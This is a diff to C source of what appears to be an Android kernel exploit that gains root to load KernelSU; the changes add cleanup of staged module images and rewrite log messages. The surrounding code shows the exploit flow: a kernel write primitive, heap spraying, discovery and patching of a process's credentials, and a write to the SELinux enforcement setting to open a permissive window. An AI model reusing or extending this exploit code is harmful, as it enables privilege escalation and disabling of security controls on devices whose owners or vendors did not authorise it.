@@ -271,6 +271,7 @@ static int mode_run(void)
         }
         if (ksu_extract_module(ksud) != 0) {
             wlog("[!] ksu: module extract failed; cannot load KernelSU\n");
+            ksu_cleanup();
             return 1;
         }
     }
@@ -284,10 +285,12 @@ static int mode_run(void)
     if (trace_enable() != 0) {
         wlog("[!] tracefs: cannot enable kmem events\n");
         ring_restore();
+        ksu_cleanup();
         return 1;
     }
     if (calibrate() != 0) {
         ring_restore();
+        ksu_cleanup();
         return 1;
     }
 
@@ -301,6 +304,9 @@ static int mode_run(void)
             break;
         }
     }
+    /* The parent only stages images; it never calls finit_module.  Drop the
+     * 700 KB bound copy before the long part of the run. */
+    ksu_release();
 
     if (discover_cred(g_cpu, g_raw, g_raw_cap, &child, &go_w, &st_r, &cred, &task) != 0) {
         wlog("[!] cred discovery failed\n");
@@ -321,6 +327,11 @@ static int mode_run(void)
      * Split responsibilities: this process holds the write primitive, so it
      * owns the SELinux window; the child holds the patched cred, so it runs
      * the manager's ksud.  Order: open window -> wake child -> wait -> close.
+     *
+     * One line, not two: the store is verified by its effect (the child's ksud
+     * report), so printing "open permissive at X" and then "permissive window
+     * open" for the same successful store was duplicated noise -- and if the
+     * store was lost, the second line still appeared on the failure path.
      */
     {
         unsigned long long target = 0;
@@ -328,11 +339,11 @@ static int mode_run(void)
 
         if (selinux_window_target(g_slide, &target) != 0)
             goto out;
-        wlog("[+] selinux: open permissive at %#llx\n", target);
         if (write_store(target, 1, g_spray) != 0)
-            wlog("[!] selinux: window store not confirmed; ksud may be denied\n");
+            wlog("[!] selinux: window store not confirmed (%#llx); ksud may be denied\n",
+                 target);
         else
-            wlog("[+] selinux: permissive window open\n");
+            wlog("[+] selinux: permissive window open at %#llx\n", target);
 
         wlog("[+] waking child for ksud late-load (safemode=%d)\n", g_safemode);
         if (write(go_w, g_safemode ? "S" : "A", 1) != 1)
@@ -445,6 +456,10 @@ out:
         kill(child, SIGKILL);
         waitpid(child, NULL, 0);
     }
+    /* Remove the extracted and staged module images and the stage script.  The
+     * child has already exited, so nothing is still reading them; the installed
+     * /data/adb/ksud is deliberately left alone. */
+    ksu_cleanup();
     ring_restore();
     return rc;
 }
